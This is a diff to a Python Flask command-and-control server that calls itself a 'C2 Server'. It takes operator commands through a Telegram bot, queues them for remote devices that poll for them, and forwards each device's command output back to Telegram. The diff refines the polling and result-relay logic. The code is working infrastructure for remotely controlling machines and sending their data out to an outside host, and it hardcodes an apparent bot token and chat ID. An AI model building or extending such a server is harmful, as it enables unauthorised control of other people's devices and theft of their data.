@@ -4,7 +4,6 @@ import requests
 import threading
 import time
 import queue
-import os
 
 BOT_TOKEN = "9271394824:AAEI4ZHAAPsja_A-NKbRyUM7n6N645pQ5n4"
 CHAT_ID = "7285086468"
@@ -65,14 +64,17 @@ def telegram_poll():
                 if not text:
                     continue
                 print(f"[tg cmd] {text}")
+
                 if text.startswith("/start"):
                     tg_send("C2 Server ready.\nSend any command — goes to device.")
                     continue
+
                 if text.startswith("/devices"):
                     with queue_lock:
                         devs = list(device_queues.keys())
                     tg_send("Devices: " + (", ".join(devs) if devs else "none"))
                     continue
+
                 if text.startswith("/cmd "):
                     parts = text[5:].split(" ", 1)
                     if len(parts) < 2:
@@ -82,8 +84,10 @@ def telegram_poll():
                     get_device_queue(dev).put(cmd)
                     tg_send(f"→ {dev}: {cmd[:80]}")
                     continue
+
                 with queue_lock:
                     devices = list(device_queues.keys())
+
                 if not devices:
                     tg_send(f"⚠️ No device. Queued: {text}")
                     get_device_queue("default").put(text)
@@ -91,6 +95,7 @@ def telegram_poll():
                     for d in devices:
                         device_queues[d].put(text)
                     tg_send(f"→ {len(devices)} device(s): {text[:80]}")
+
         except Exception as e:
             print(f"[tg loop err] {e}")
         time.sleep(1)
@@ -112,11 +117,12 @@ def ensure_poll():
 @app.route("/poll", methods=["GET"])
 def poll():
     device_id = request.args.get("device", "default")
-    get_device_queue(device_id)
     q = get_device_queue(device_id)
-    cmd = None
+    cmd = ""
     try:
-        cmd = q.get_nowait()
+        c = q.get_nowait()
+        if c is not None:
+            cmd = str(c)
     except queue.Empty:
         pass
     return jsonify({"cmd": cmd})
@@ -128,7 +134,8 @@ def result():
     device_id = data.get("device", "default")
     output = data.get("output", "")
     command = data.get("command", "")
-    tg_send(f"📩 [{device_id}]\n{command}\n---\n{output}")
+    if command and command != "null":
+        tg_send(f"📩 [{device_id}]\n{command}\n---\n{output}")
     return jsonify({"ok": True})
 
 
